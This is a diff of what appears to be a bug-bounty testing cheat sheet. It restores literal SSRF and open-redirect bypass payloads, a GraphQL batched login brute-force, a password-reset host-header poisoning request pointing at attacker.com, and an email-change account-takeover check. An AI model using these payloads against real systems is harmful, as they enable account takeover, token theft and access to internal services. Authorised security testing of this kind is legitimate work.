@@ -552,7 +552,7 @@ grep -rn "TODO\|FIXME\|not signed\|not verified\|for now" --include="*.rs" | gre
 | IPv6-mapped | `http://[::ffff:127.0.0.1]/` | IPv4-mapped IPv6 |
 | Redirect chain | `http://attacker.com/302->http://[REDACTED_IP]` | Check each hop |
 | DNS rebinding | Register domain resolving to 127.0.0.1 | First check = external, fetch = internal |
-| URL encoding | `http://<EMAIL-REDACTED>` | Parser confusion |
+| URL encoding | `http://127.0.0.1%2523@attacker.com` | Parser confusion |
 | Enclosed alphanumeric | `http://①②⑦.⓪.⓪.①` | Unicode numerals |
 | Protocol smuggling | `gopher://127.0.0.1:6379/_INFO` | Redis/other protocols |
 
@@ -580,7 +580,7 @@ Use these when chaining open redirect into OAuth code theft:
 | Double URL encoding | `%252F%252F` | Decodes to `//` after double decode |
 | Backslash | `https://target.com\@evil.com` | Some parsers normalize `\` to `/` |
 | Missing protocol | `//evil.com` | Protocol-relative |
-| @-trick | `https://<EMAIL-REDACTED>` | target.com becomes username |
+| @-trick | `https://target.com@evil.com` | target.com becomes username |
 | Protocol-relative | `///evil.com` | Triple slash |
 | Tab/newline injection | `//evil%[EXAMPLE_DOMAIN]` | Whitespace in hostname |
 | Fragment trick | `https://evil.com#target.com` | Fragment misleads validation |
@@ -722,8 +722,8 @@ SeLeCt * FrOm uSeRs
 ### Batching Attack (Rate Limit Bypass)
 ```json
 [
-  {"query": "{ login(email: \"<EMAIL-REDACTED>\", password: \"pass1\") }"},
-  {"query": "{ login(email: \"<EMAIL-REDACTED>\", password: \"pass2\") }"},
+  {"query": "{ login(email: \"user@test.com\", password: \"pass1\") }"},
+  {"query": "{ login(email: \"user@test.com\", password: \"pass2\") }"},
   "...100 more..."
 ]
 ```
@@ -1198,7 +1198,7 @@ nuclei -l /tmp/subs.txt -t ~/nuclei-templates/takeovers/ -o /tmp/takeovers.txt
 POST /forgot-password
 Host: attacker.com
 Content-Type: application/x-www-form-urlencoded
-email=<EMAIL-REDACTED>
+email=victim@company.com
 # If reset link = https://attacker.com/reset?token=XXXX -> ATO
 # Also try: X-Forwarded-Host, X-Host, X-Forwarded-Server
 ```
@@ -1218,7 +1218,7 @@ Request token -> wait 2 hours -> use it -> still works? Request token #1 -> requ
 ### Path 5: Email Change Without Re-Authentication
 ```bash
 PUT /api/user/email
-{"new_email": "<EMAIL-REDACTED>"}
+{"new_email": "attacker@evil.com"}
 # If no current_password required -> attacker changes email -> locks out victim
 ```
 
